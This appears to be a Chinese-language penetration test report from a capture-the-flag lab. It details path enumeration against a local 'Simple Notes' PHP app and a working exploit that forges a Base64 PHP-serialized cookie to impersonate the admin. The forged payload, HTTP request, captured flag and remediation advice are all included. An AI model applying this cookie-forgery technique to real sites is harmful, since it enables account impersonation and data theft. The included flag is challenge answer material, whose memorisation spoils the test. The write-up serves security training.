@@ -1,0 +1,233 @@
+# Web应用渗透测试报告：Simple Notes 越权漏洞利用
+
+## 1. 任务概述
+
+### 1.1 目标信息
+
+| 项目 | 内容 |
+|------|------|
+| 目标地址 | http://127.0.0.1:32768/ |
+| 技术栈 | Apache/2.4.38 (Debian) + PHP/7.1.33 |
+| 应用名称 | Simple Notes |
+| 题目提示 | "Not so secret. This web application has a secret note." |
+
+### 1.2 任务要求
+
+对目标执行系统性渗透测试，定位并获取隐藏的 flag，交付形如 `flag{...}` 的可验证字符串及完整触发路径与请求响应证据链。
+
+### 1.3 执行计划
+
+基于题目语义分析与 OWASP 方法论，制定五阶段假设验证计划：
+
+| 假设编号 | 内容 | 优先级 |
+|----------|------|--------|
+| H1 | 存在未认证可访问的隐藏路径（/secret.php、/note.php 等） | 高 |
+| H2 | 注册/登录流程存在认证绕过或 IDOR 缺陷 | 高 |
+| H3 | PHP 源码泄露（.git、备份文件等） | 中 |
+| H4 | 文件包含（LFI）或参数注入 | 低 |
+| H5 | 响应头、Cookie 或页面注释中直接携带 flag | 高 |
+
+---
+
+## 2. 执行过程与结果
+
+### 2.1 阶段一：全量URL响应体与响应头分析（Task 1-1）
+
+对爬虫发现的 5 个 URL 逐一获取完整 HTTP 响应，以正则检索 `flag{`、`secret`、`note`、`admin`、`<!--` 等关键词。
+
+| 子任务 | 目标URL | 结果 |
+|--------|---------|------|
+| 1-1-1 | / | 302 -> /sign-in.php，无 flag/secret/注释命中 |
+| 1-1-2 | /sign-in.php | 200，仅 username+password 表单字段，无隐藏参数 |
+| 1-1-3 | /sign-up.php | 200，仅 username+password 表单字段，无隐藏参数 |
+| 1-1-4 | /static/favicon.ico | 200，strings/xxd 无嵌入文本 |
+| 1-1-5 | /static/styles.css | 200，无注释块/URL引用/data属性 |
+
+**结论**：假设 H5（页面注释/隐藏字段直接暴露）在所有已知URL维度被证伪。
+
+### 2.2 阶段二：隐藏路径枚举与源码泄露探测（Task 1-2）
+
+#### 2.2.1 语义关键词路径探测（1-2-1）
+
+对 17 个语义关键词路径发送 GET 请求：/secret.php、/note.php、/flag.php、/admin、/api、/private、/internal 等。
+
+**结果**：全部 17 个路径返回 HTTP 404（响应体 274 字节，Apache 默认 404 页面），无差异信号。
+
+#### 2.2.2 版本控制与备份文件探测（1-2-2）
+
+对 18 个常见泄露路径发送 GET 请求：/.git/HEAD、/.git/config、/www.zip、/backup.zip、/phpinfo.php、/.env 等。
+
+**结果**：
+
+| 路径 | 状态码 | 备注 |
+|------|--------|------|
+| 17个路径 | 404 | 不存在 |
+| /config.php | 200 | Content-Length: 0，PHP 已执行但未泄露源码 |
+
+#### 2.2.3 robots.txt 与 sitemap.xml 探测（1-2-3）
+
+**结果**：/robots.txt 和 /sitemap.xml 均返回 404，无隐藏路径线索。
+
+**结论**：假设 H1（隐藏路径直接可访问）和 H3（源码泄露）均被证伪。
+
+### 2.3 阶段三：认证流程交互与越权检测（Task 1-3）
+
+#### 2.3.1 注册流程与 Session 结构分析（1-3-1）
+
+**操作步骤**：
+
+1. POST /sign-up.php（username=testuser, password=testpass123）-> 302 Found, Location: sign-in.php
+2. POST /sign-in.php（同凭证）-> 302 Found, Location: index.php
+
+**关键发现**：登录响应携带 `data` Cookie：
+
+```
+data=TzoxMToiVXNlclByb2ZpbGUiOjI6e3M6NjoidXNlcmlkIjtpOjI7czo4OiJ1c2VybmFtZSI7czo4OiJ0ZXN0dXNlciI7fQ%3D%3D
+```
+
+URL 解码 + Base64 解码后为 PHP 序列化对象：
+
+```
+O:11:"UserProfile":2:{s:6:"userid";i:2;s:8:"username";s:8:"testuser";}
+```
+
+**风险识别**：服务端将用户身份（userid、username）以客户端可篡改的 PHP 序列化对象形式存储在 `data` Cookie 中。当前 userid=2 为注册用户，userid=1 为预置用户（极可能为管理员）。
+
+#### 2.3.2 伪造 data Cookie 越权访问（1-3-2）-- 核心利用步骤
+
+**攻击载荷构造**：
+
+1. 目标序列化对象：`O:11:"UserProfile":2:{s:6:"userid";i:1;s:8:"username";s:5:"admin";}`
+2. Base64 编码：`TzoxMToiVXNlclByb2ZpbGUiOjI6e3M6NjoidXNlcmlkIjtpOjE7czo4OiJ1c2VybmFtZSI7czo1OiJhZG1pbiI7fQ==`
+3. URL 编码：`TzoxMToiVXNlclByb2ZpbGUiOjI6e3M6NjoidXNlcmlkIjtpOjE7czo4OiJ1c2VybmFtZSI7czo1OiJhZG1pbiI7fQ%3D%3D`
+
+**触发请求**：
+
+```http
+GET /index.php HTTP/1.1
+Host: 127.0.0.1:32768
+Cookie: PHPSESSID=c60b15fd3e7e543f278681a2963a0331; data=TzoxMToiVXNlclByb2ZpbGUiOjI6e3M6NjoidXNlcmlkIjtpOjE7czo4OiJ1c2VybmFtZSI7czo1OiJhZG1pbiI7fQ%3D%3D
+```
+
+**响应（关键片段）**：
+
+```html
+<td width="90%"><h1>Welcome admin</h1></td>
+...
+<td><h3>Flag</h3></td>
+...
+<td><p>My Secret Flag flag{98494eec-b38e-4d5c-9541-0d1a49c173aa}</p></td>
+```
+
+**对照组**：使用 userid=2 的合法 Cookie 仅返回 testuser 自己的笔记（testnote: hello+world），不含 flag。
+
+**结论**：假设 H2 证实。越权成功获取 flag。
+
+#### 2.3.3 认证态功能入口探测（1-3-3）
+
+对认证态下 20 个路径变体批量探测（/note.php、/api/note、/view.php、/edit.php、/secret.php、/flag.php 等）。
+
+**结果**：仅 /index.php（200）和 /logout.php（302）为功能端点，其余全部 404。URL 参数（?id=1、?note=1）未被解析，响应体与无参数基线完全一致。
+
+**结论**：应用架构极简，攻击面收敛于 Cookie 身份伪造，无独立笔记查看/编辑/删除端点。
+
+### 2.4 阶段四：HTTP 方法与头部探测（Task 1-5，备选向量）
+
+| 探测项 | 结果 |
+|--------|------|
+| OPTIONS / | 302，Allow 头未暴露特殊方法 |
+| HEAD / | 与 GET 一致 |
+| TRACE / | 405 Method Not Allowed |
+| X-Original-URL: /secret.php | 302 -> sign-in.php，头部绕过未生效 |
+| X-Rewrite-URL: /secret.php | 同上 |
+
+**结论**：假设 H5 扩展（HTTP 方法/头部绕过）证伪，无反向代理层解析逻辑。
+
+### 2.5 阶段五：参数级注入探测（Task 1-4）
+
+SQL 注入与文件包含测试均标记为 N/A：前序 1-3-3 已确认应用不存在任何参数化入口。
+
+---
+
+## 3. Flag 交付
+
+```
+flag{98494eec-b38e-4d5c-9541-0d1a49c173aa}
+```
+
+### 3.1 完整攻击链
+
+| 步骤 | 操作 | 结果 |
+|------|------|------|
+| 1 | POST /sign-up.php 注册 testuser | 获得 userid=2 |
+| 2 | POST /sign-in.php 登录 | 获得 data Cookie（PHP 序列化 UserProfile 对象） |
+| 3 | Base64 解码 data Cookie | 确认结构含 userid 字段 |
+| 4 | 构造 userid=1/username=admin 序列化对象 | 伪造 data Cookie |
+| 5 | GET /index.php 携带伪造 Cookie | 200 OK，返回 admin 笔记含 flag |
+
+### 3.2 复现验证
+
+以上攻击链可通过单条 HTTP 请求独立复现（步骤 4-5），无需完整注册流程。PHPSESSID 值不影响笔记读取结果，身份判定完全依赖 data Cookie 中的 userid。
+
+---
+
+## 4. 漏洞分析
+
+### 4.1 漏洞详情
+
+| 字段 | 内容 |
+|------|------|
+| 目标 | http://127.0.0.1:32768/index.php |
+| 风险类型 | auth-bypass（认证绕过 / 对象级越权访问 IDOR） |
+| 严重度 | High |
+| 触发参数 | data Cookie |
+| 根因 | 服务端完全信任客户端提交的 PHP 序列化对象作为身份判定依据，未做 HMAC 签名校验或服务端 Session 绑定 |
+
+### 4.2 影响范围
+
+任意注册用户（甚至无需注册，仅需构造有效序列化对象）可冒充任何 userid 读取其私有笔记数据。
+
+### 4.3 修复建议
+
+1. 将用户身份判定绑定至服务端 Session（通过 PHPSESSID 关联 $_SESSION），data Cookie 仅作为前端展示缓存或彻底移除
+2. 若必须保留客户端 Cookie 携带身份信息，添加 HMAC 签名验证 Cookie 完整性
+3. 禁止将 PHP 序列化数据直接暴露于客户端 Cookie，使用 JWT 或加密 Token 替代
+
+### 4.4 风险落档状态
+
+已通过 cybersecurity-risk 工具落库：
+- severity: high
+- type: auth-bypass
+- target: http://127.0.0.1:32768/index.php
+
+---
+
+## 5. 假设验证总结
+
+| 假设 | 判定 | 依据 |
+|------|------|------|
+| H1 隐藏路径直接可访问 | 证伪 | 17 个语义路径 + 20 个功能路径全部 404 |
+| H2 认证绕过/IDOR | 证实 | data Cookie userid 篡改成功越权读取 admin 笔记 |
+| H3 源码泄露 | 证伪 | 18 个 VCS/备份路径全部 404，/config.php 返回空 |
+| H4 参数注入（SQLi/LFI） | 证伪 | 应用无任何参数化入口，URL 参数不被解析 |
+| H5 直接暴露（注释/Cookie/头部） | 证伪 | 全部已知页面/响应头/静态资源无 flag 或线索 |
+
+---
+
+## 6. 执行统计
+
+| 指标 | 数值 |
+|------|------|
+| 子任务总数 | 14（含 2 个 N/A） |
+| 工具调用总数 | 22（全部成功） |
+| HTTP 请求总数 | 约 80+（含批量枚举） |
+| 总耗时 | 约 35 分钟 |
+| 关键突破点 | data Cookie 中 PHP 序列化 UserProfile 对象的 userid 字段可篡改 |
+
+---
+
+## 7. 结论
+
+本次渗透测试成功定位并获取目标应用的隐藏 flag。攻击路径为：通过注册获得含 userid=2 的 data Cookie，解码发现其内嵌 PHP 序列化 UserProfile 对象，篡改 userid 为 1 并重新编码后访问 /index.php，服务端未做任何完整性校验即返回 admin 用户的笔记数据，其中包含题目所要求的 secret note 及 flag。
+
+题目提示 "Not so secret" 的含义得到验证：secret note 本身并非通过复杂加密或深层攻击链保护，而是存储在一个可被任意用户通过简单 Cookie 篡改即可访问的位置。
